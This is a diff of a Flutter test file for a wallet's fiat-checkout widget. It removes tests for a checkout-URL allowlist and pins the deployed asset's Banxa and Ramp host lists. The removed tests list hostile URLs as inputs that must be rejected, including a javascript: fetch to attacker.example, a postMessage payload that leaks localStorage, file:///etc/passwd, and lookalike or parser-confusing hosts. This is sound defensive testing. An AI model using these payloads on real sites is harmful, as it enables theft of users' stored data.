@@ -2,155 +2,14 @@ import 'dart:convert';
 import 'dart:io';
 
 import 'package:flutter_test/flutter_test.dart';
-import 'package:web_dex/bloc/fiat/base_fiat_provider.dart';
-import 'package:web_dex/bloc/fiat/fiat_checkout_url_allowlist.dart';
 
-/// Pins the checkout-URL check on both sides: the Dart caller, and the
-/// deployed HTML asset that already-shipped builds fetch from production.
+/// Pins the checkout wrapper page that already-shipped desktop and mobile
+/// builds load from production for their Banxa and Ramp checkouts, and the
+/// hosting config that serves it. Current builds no longer use the page.
 const String _widgetAssetPath = 'assets/web_pages/fiat_widget.html';
 const String _widgetScriptPath = 'assets/web_pages/fiat_widget.js';
 
 void main() {
-  group('Fiat checkout URL allowlist:', () {
-    test('accepts the known provider checkout hosts', () {
-      for (final host in kFiatCheckoutAllowedHosts) {
-        expect(
-          isAllowedFiatCheckoutUrl('https://$host/checkout?orderId=abc'),
-          isTrue,
-          reason: '$host should be an approved checkout host',
-        );
-      }
-    });
-
-    test('accepts sub-domains of the provider domains', () {
-      expect(isAllowedFiatCheckoutUrl('https://gleec.banxa.com/'), isTrue);
-      expect(isAllowedFiatCheckoutUrl('https://banxa.com/'), isTrue);
-      expect(isAllowedFiatCheckoutUrl('https://a.b.ramp.network/'), isTrue);
-    });
-
-    test('rejects every non-https scheme', () {
-      const hostile = <String>[
-        'javascript:fetch("https://attacker.example",{method:"POST"})',
-        // The exact payload shape from the disclosure.
-        "javascript:parent.postMessage(JSON.stringify(localStorage),'*')",
-        'data:text/html,<script>alert(1)</script>',
-        'blob:https://komodo.banxa.com/1234',
-        'file:///etc/passwd',
-        'http://komodo.banxa.com/',
-        'vbscript:msgbox(1)',
-      ];
-
-      for (final url in hostile) {
-        expect(
-          isAllowedFiatCheckoutUrl(url),
-          isFalse,
-          reason: '$url must not reach the iframe',
-        );
-      }
-    });
-
-    test('rejects hosts that only look like a provider', () {
-      const lookalikes = <String>[
-        'https://attacker.example/',
-        // Suffix matching without the leading dot would accept this.
-        'https://evilbanxa.com/',
-        'https://notramp.network/',
-        // The provider name as a sub-domain of someone else's domain.
-        'https://komodo.banxa.com.attacker.example/',
-        'https://banxa.com.attacker.example/',
-        // Credentials make the real host the part after the `@`.
-        'https://komodo.banxa.com@attacker.example/',
-        'https://komodo.banxa.com:pass@attacker.example/',
-      ];
-
-      for (final url in lookalikes) {
-        expect(
-          isAllowedFiatCheckoutUrl(url),
-          isFalse,
-          reason: '$url must not reach the iframe',
-        );
-      }
-    });
-
-    test('rejects URLs that two parsers would read differently', () {
-      // Dart treats the backslash as part of the userinfo; a browser treats it
-      // as a path separator, so the two disagree about which host this is.
-      expect(
-        isAllowedFiatCheckoutUrl(
-          r'https://attacker.example\@komodo.banxa.com/',
-        ),
-        isFalse,
-      );
-      // Browsers strip tabs and newlines before parsing; Dart does not.
-      expect(isAllowedFiatCheckoutUrl('https://attacker.example\t/'), isFalse);
-      expect(isAllowedFiatCheckoutUrl('https://komodo.banxa\n.com/'), isFalse);
-    });
-
-    test('rejects empty, relative and unparseable values', () {
-      expect(isAllowedFiatCheckoutUrl(null), isFalse);
-      expect(isAllowedFiatCheckoutUrl(''), isFalse);
-      expect(isAllowedFiatCheckoutUrl('//komodo.banxa.com/'), isFalse);
-      expect(isAllowedFiatCheckoutUrl('/checkout'), isFalse);
-      expect(isAllowedFiatCheckoutUrl('komodo.banxa.com'), isFalse);
-      expect(isAllowedFiatCheckoutUrl('https:/komodo.banxa.com'), isFalse);
-    });
-
-    test('normalises case and the fully-qualified trailing dot', () {
-      expect(isAllowedFiatCheckoutUrl('https://KOMODO.BANXA.COM/'), isTrue);
-      expect(isAllowedFiatCheckoutHost('komodo.banxa.com.'), isTrue);
-      expect(isAllowedFiatCheckoutHost(''), isFalse);
-    });
-  });
-
-  group('fiatWrapperPageUrl:', () {
-    // Chosen so that its standard-base64 encoding contains both `+` and `/`,
-    // which is what makes the escaping below observable at all.
-    const providerUrl = 'https://komodo.banxa.com/checkout?orderId=aa~bb?ref=x';
-
-    test('refuses to wrap a URL that is not an approved provider', () {
-      expect(
-        () => BaseFiatProvider.fiatWrapperPageUrl('javascript:alert(1)'),
-        throwsArgumentError,
-      );
-      expect(
-        () => BaseFiatProvider.fiatWrapperPageUrl('https://attacker.example/'),
-        throwsArgumentError,
-      );
-    });
-
-    test('escapes the payload so URLSearchParams cannot corrupt it', () {
-      final wrapped = BaseFiatProvider.fiatWrapperPageUrl(providerUrl);
-      final rawQuery = Uri.parse(wrapped).query;
-
-      expect(base64.encode(utf8.encode(providerUrl)), contains('+'));
-      // The wrapper page reads this parameter with URLSearchParams, which
-      // decodes a literal `+` in the query as a space. Escaped, it survives.
-      expect(
-        rawQuery,
-        isNot(contains('+')),
-        reason: 'a literal `+` on the wire is read back as a space',
-      );
-    });
-
-    test('stays decodable by the wrapper page already deployed to users', () {
-      // That page calls `atob` directly, which rejects base64url's `-`/`_`.
-      final wrapped = BaseFiatProvider.fiatWrapperPageUrl(providerUrl);
-      final param = Uri.parse(wrapped).queryParameters['fiatUrl'];
-
-      expect(param, isNotNull);
-      expect(
-        param,
-        isNot(matches(RegExp('[-_]'))),
-        reason: 'base64url is not decodable by the deployed wrapper page',
-      );
-      expect(
-        utf8.decode(base64.decode(param!)),
-        providerUrl,
-        reason: 'the deployed wrapper page must recover the exact provider URL',
-      );
-    });
-  });
-
   group('fiat_widget.html:', () {
     late String widgetSource;
 
@@ -170,9 +29,8 @@ void main() {
       final html = File(_widgetAssetPath).readAsStringSync();
       expect(html, contains('<script src="fiat_widget.js"></script>'));
       expect(html, isNot(contains('<script>')));
-      final redirect = File(
-        'assets/web_pages/checkout_status_redirect.html',
-      ).readAsStringSync();
+      final redirect = File('assets/web_pages/checkout_status_redirect.html')
+          .readAsStringSync();
       expect(
         redirect,
         contains('<script src="checkout_status_redirect.js"></script>'),
@@ -180,17 +38,22 @@ void main() {
       expect(redirect, isNot(contains('<script>')));
     });
 
-    test('carries the same allowlists as the Dart source', () {
+    test('frames only Banxa and Ramp checkouts', () {
       expect(
         _jsStringArray(widgetSource, 'KOMODO_ALLOWED_CHECKOUT_HOSTS'),
-        kFiatCheckoutAllowedHosts,
+        const [
+          'komodo.banxa.com',
+          'komodo.banxa-sandbox.com',
+          'app.ramp.network',
+          'app.demo.ramp.network',
+        ],
         reason:
             'the deployed asset defends already-shipped clients on its '
-            'own, so its host list has to match this one exactly',
+            'own, so its host list must not widen',
       );
       expect(
         _jsStringArray(widgetSource, 'KOMODO_ALLOWED_CHECKOUT_DOMAINS'),
-        kFiatCheckoutAllowedDomains,
+        const ['banxa.com', 'banxa-sandbox.com', 'ramp.network'],
       );
     });
 
@@ -378,14 +241,14 @@ final RegExp _wildcardPostMessage = RegExp(
 /// Reads a `var <name> = ['a', 'b'];` array out of the widget's bundled script.
 ///
 /// Strict on purpose. This helper exists to notice when the deployed asset's
-/// allowlist stops matching the Dart one, so every way of writing an entry
+/// allowlist changes, so every way of writing an entry
 /// that it cannot read has to be an error rather than a quietly shorter list:
 /// a second declaration, a commented-out entry, a double-quoted entry, or an
 /// element that is not a string literal at all.
 List<String> _jsStringArray(String source, String name) {
-  final declarations = RegExp(
-    '$name\\s*=\\s*\\[([^\\]]*)\\]',
-  ).allMatches(source).toList();
+  final declarations = RegExp('$name\\s*=\\s*\\[([^\\]]*)\\]')
+      .allMatches(source)
+      .toList();
   expect(
     declarations,
     hasLength(1),
